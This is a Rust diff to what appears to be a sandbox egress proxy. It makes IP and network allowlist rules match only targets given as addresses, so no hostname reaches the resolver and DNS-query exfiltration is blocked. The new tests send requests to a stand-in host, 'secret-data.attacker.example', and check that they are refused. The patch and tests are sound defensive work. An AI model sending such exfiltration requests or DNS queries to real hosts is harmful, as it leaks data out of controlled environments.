@@ -212,9 +212,13 @@ enum Rule {
     /// `*.example.com`, kept as `.example.com`: every name below it, at any
     /// depth, but not the domain itself.
     Subdomains(String),
-    /// `203.0.113.7`: that address.
+    /// `203.0.113.7`: that address, asked for as an address. It never lets
+    /// a name through, whatever the name resolves to: otherwise any name
+    /// would reach the host's resolver, and a Seat could send data out in
+    /// DNS queries.
     Ip(IpAddr),
-    /// `198.51.100.0/24`: every address in it.
+    /// `198.51.100.0/24`: every address in it, asked for as an address;
+    /// never a name, as with [`Rule::Ip`].
     Network {
         /// The range's first address.
         base: IpAddr,
@@ -288,24 +292,25 @@ impl Rule {
     }
 
     /// Whether this entry lets the Seat reach `target` at `ip`, a canonical
-    /// address `target` resolved to.
+    /// address `target` resolved to. Name rules govern names, and address
+    /// rules addresses asked for as such.
     fn matches(&self, target: &Target, ip: IpAddr) -> bool {
         match (self, target) {
             (Self::Host(host), Target::Name(name)) => host == name,
             (Self::Subdomains(suffix), Target::Name(name)) => name.ends_with(suffix.as_str()),
-            (Self::Ip(allowed), _) => *allowed == ip,
-            (Self::Network { base, prefix }, _) => in_network(ip, *base, *prefix),
+            (Self::Ip(allowed), Target::Ip(_)) => *allowed == ip,
+            (Self::Network { base, prefix }, Target::Ip(_)) => in_network(ip, *base, *prefix),
             _ => false,
         }
     }
 
-    /// Whether this entry could let the Seat reach the host `name`, at
-    /// some address it might resolve to.
+    /// Whether this entry could let the Seat reach the host `name`: only a
+    /// rule naming it, so only those names reach the host's resolver.
     fn may_match_name(&self, name: &str) -> bool {
         match self {
             Self::Host(host) => host == name,
             Self::Subdomains(suffix) => name.ends_with(suffix.as_str()),
-            Self::Ip(_) | Self::Network { .. } => true,
+            Self::Ip(_) | Self::Network { .. } => false,
         }
     }
 }
@@ -917,11 +922,10 @@ mod tests {
     }
 
     #[test]
-    fn addresses_and_ranges_match_what_names_resolve_to() {
+    fn addresses_and_ranges_match_addresses_only() {
         let guard = guard(&["198.51.100.0/24", "2001:db8::/32", "203.0.113.7"]);
         for (host, address) in [
             ("198.51.100.9", "198.51.100.9"),
-            ("api.example.com", "198.51.100.200"),
             ("[2001:db8::1]", "2001:db8::1"),
             ("203.0.113.7", "203.0.113.7"),
             ("[::ffff:203.0.113.7]", "::ffff:203.0.113.7"),
@@ -930,6 +934,8 @@ mod tests {
         }
         for (host, address) in [
             ("198.51.101.1", "198.51.101.1"),
+            ("api.example.com", "198.51.100.200"),
+            ("api.example.com", "203.0.113.7"),
             ("api.example.com", "203.0.113.8"),
             ("[2001:db9::1]", "2001:db9::1"),
         ] {
@@ -1283,11 +1289,75 @@ mod tests {
     }
 
     #[tokio::test]
-    async fn address_rules_let_names_resolve_into_them() {
-        let harness = Harness::start(&["203.0.113.0/24"]).await;
-        let (head, _) = harness.connect("allowed.example:443").await;
+    async fn address_rules_never_let_a_name_reach_the_resolver() {
+        for rule in [PUBLIC, "203.0.113.0/24"] {
+            let harness = Harness::start(&[rule]).await;
+            for target in ["secret-data.attacker.example:443", "allowed.example:443"] {
+                let (head, _) = harness.connect(target).await;
+                assert!(head.starts_with("HTTP/1.1 403"), "{rule} {target}: {head}");
+            }
+            let (head, _) = harness
+                .send(
+                    "GET http://secret-data.attacker.example/ HTTP/1.1\r\n\
+                     Host: secret-data.attacker.example\r\n\r\n",
+                )
+                .await;
+            assert!(head.starts_with("HTTP/1.1 403"), "{rule}: {head}");
+            assert_eq!(harness.resolved(), Vec::<String>::new(), "{rule}");
+            assert_eq!(harness.dialed(), Vec::<SocketAddr>::new(), "{rule}");
+        }
+    }
+
+    #[tokio::test]
+    async fn address_rules_allow_addresses_asked_for_as_such() {
+        for rule in [PUBLIC, "203.0.113.0/24"] {
+            let harness = Harness::start(&[rule]).await;
+            let (head, mut tunnel) = harness.connect(&format!("{PUBLIC}:443")).await;
+            assert!(head.starts_with("HTTP/1.1 200"), "{rule}: {head}");
+            assert!(echoes(&mut tunnel).await);
+            let (head, _) = harness
+                .send(&format!(
+                    "GET http://{PUBLIC}/a HTTP/1.1\r\nHost: {PUBLIC}\r\n\r\n"
+                ))
+                .await;
+            assert!(head.starts_with("HTTP/1.1 200"), "{rule}: {head}");
+
+            let (head, _) = harness.connect("198.51.100.1:443").await;
+            assert!(head.starts_with("HTTP/1.1 403"), "{rule}: {head}");
+            let (head, _) = harness
+                .send("GET http://198.51.100.1/ HTTP/1.1\r\nHost: 198.51.100.1\r\n\r\n")
+                .await;
+            assert!(head.starts_with("HTTP/1.1 403"), "{rule}: {head}");
+            assert_eq!(harness.resolved(), Vec::<String>::new(), "{rule}");
+            assert_eq!(
+                harness.dialed(),
+                vec![
+                    SocketAddr::new(ip(PUBLIC), 443),
+                    SocketAddr::new(ip(PUBLIC), 80)
+                ],
+                "{rule}"
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn name_and_address_rules_each_govern_their_own_targets() {
+        let harness = Harness::start(&["allowed.example", "198.51.100.7"]).await;
+        let (head, mut tunnel) = harness.connect("allowed.example:443").await;
+        assert!(head.starts_with("HTTP/1.1 200"), "{head}");
+        assert!(echoes(&mut tunnel).await);
+        let (head, _) = harness.connect("other.example:443").await;
+        assert!(head.starts_with("HTTP/1.1 403"), "{head}");
+        let (head, _) = harness.connect("198.51.100.7:443").await;
         assert!(head.starts_with("HTTP/1.1 200"), "{head}");
         assert_eq!(harness.resolved(), ["allowed.example"]);
+        assert_eq!(
+            harness.dialed(),
+            vec![
+                SocketAddr::new(ip(PUBLIC), 443),
+                SocketAddr::new(ip("198.51.100.7"), 443)
+            ]
+        );
     }
 
     #[tokio::test]
